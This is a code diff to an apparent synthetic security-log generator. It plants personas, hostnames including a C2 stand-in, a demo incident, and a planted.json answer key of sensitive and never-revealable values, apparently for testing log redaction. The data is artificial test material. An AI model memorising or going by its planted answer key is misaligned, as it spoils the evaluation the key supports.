+        machines = [p["host"] for p in everyone] + list(SERVERS) + list(self.LINUX) + ["SRV-APP01", "WS-0171", "mac-0104", "mac-0109", GATEWAY[0]]
+        outside = ["KALI-VM7", "WIN-TEST", "SCANNER01"] + [h + ".example.com" for h in ("api", "cdn", "mail", "login", "files")] + [C2_HOST]
         ips = set(re.findall(r"(?<![0-9a-z.])(?:10\.20|192\.0\.2|198\.51\.100|203\.0\.113|224\.0)\.[0-9.]*[0-9]", written)) | set(re.findall(r"2001:db8:[0-9a-f:]*[0-9a-f]|fe80::1", written))
         old_logon, old_full = RENAMED_FROM
         sid = lambda n: self.people[n]["sid"]  # noqa: E731
         sensitive = {
-            "username": sorted([p["logon"] for p in everyone] + [old_logon]),
+            "username": sorted([p["logon"] for p in everyone] + [old_logon] + GUESSED),
             "sid": sorted([p["sid"] for p in everyone] + [f"{OLD_DOMAIN_SID}-{n}" for n in (5112, 5109, 5203)] + list(COMPUTER_SIDS.values()) + [LOCAL_SID]),
             "person_name": sorted([p["full"] for p in everyone] + [old_full]),
             "email": sorted([p["mail"] for p in everyone] + [p["upn"] for p in everyone] + [f"{old_logon}@{MAIL}", f"{old_logon}@{FQDN}"]),
@@ -997,10 +1230,11 @@ Additional Information:
             "device_id": sorted(self.device_ids),
             "address_part": ["Austin HQ", "Dublin"],
         }
-        short = {"web01", "app01", "pgsql01"}  # so short that they occur by chance in the text of an index
+        short = set(self.linux)  # so short that they occur by chance in the text of an index
         sensitive["hostname"] = [h for h in sensitive["hostname"] if h not in short]
         return {
             "sensitive": {c: [v for v in vs if v.lower() in written] for c, vs in sensitive.items()},
+            "short_hostnames": sorted(short),
             "never_revealable": self.secrets,
             "row_counts": {t: {**c, "total": sum(c.values())} for t, c in sorted(self.counts.items())},
             "personas": {
@@ -1063,8 +1297,8 @@ Additional Information:
                         {"table": "authentication", "source": "syslog", "column": "src_endpoint_ip_idx", "count": 1},
                         {"table": "network_activity", "source": "windows_sysmon", "column": "src_endpoint_ip_idx", "count": 1}],
                 },
+                "demo_incident": self.incident_facts(),
                 "near_misses": NEAR_MISSES,
-                "short_hostnames": sorted(short),
                 "stays_clear": {"src_endpoint_ip_tok": ["127.0.0.1", "::1"], "user_domain_tok": ["CORP", "NT AUTHORITY"], "user_name_tok": ["SYSTEM", "DWM-1", "UMFD-0", "ANONYMOUS LOGON", "root"], "user_sid_tok": ["S-1-5-18", "S-1-5-7", "S-1-5-90-0-1", DOMAIN_SID + "-500"]},
             },
         }
@@ -1073,16 +1307,33 @@ Additional Information:
 def main():
     ap = argparse.ArgumentParser(description=__doc__.split("\n")[0])
     ap.add_argument("--out", required=True)
-    ap.add_argument("--rows", type=int, default=2000, help="background events, added to about 120 fixed ones")
+    ap.add_argument("--rows", type=int, default=2000, help="background events, added to about 270 fixed ones")
     ap.add_argument("--seed", type=int, default=7)
+    ap.add_argument("--people", type=int, help=f"people added to the fixed ones, up to {MAX_PEOPLE}; the demo uses 2000")
+    ap.add_argument("--days", type=int, help="days of background, at least 3, up to 2026-12-16; the demo uses 30 (default with --people)")
     a = ap.parse_args()
+    demo = a.people is not None or a.days is not None
+    if not 0 <= (a.people or 0) <= MAX_PEOPLE or a.days is not None and not 3 <= a.days <= 365:
+        ap.error(f"--people: 0 to {MAX_PEOPLE}; --days: 3 to 365")
     g = Gen(a.seed)
+    if demo:
+        g.populate(a.people or 0)
     g.personas()
     g.coverage()
     g.directory()
-    for _ in range(max(a.rows, 0)):
-        g.noise()
-    g.write(a.out)
+    g.incident()
+    if demo:
+        g.export_population(g.new_people[:SAMPLE])
+        written = g.text()
+        g.export_population(g.new_people[SAMPLE:])
+        g.stream(a.out, max(a.rows, 0), a.days or 30)
+    else:
+        for _ in range(max(a.rows, 0)):
+            g.noise()
+        written = g.write(a.out)
+    with open(os.path.join(a.out, "planted.json"), "w", encoding="utf-8", newline="\n") as f:
+        json.dump(g.planted(written), f, indent=2, sort_keys=True)
+        f.write("\n")
     print(json.dumps({t: sum(c.values()) for t, c in sorted(g.counts.items())}))
 
 
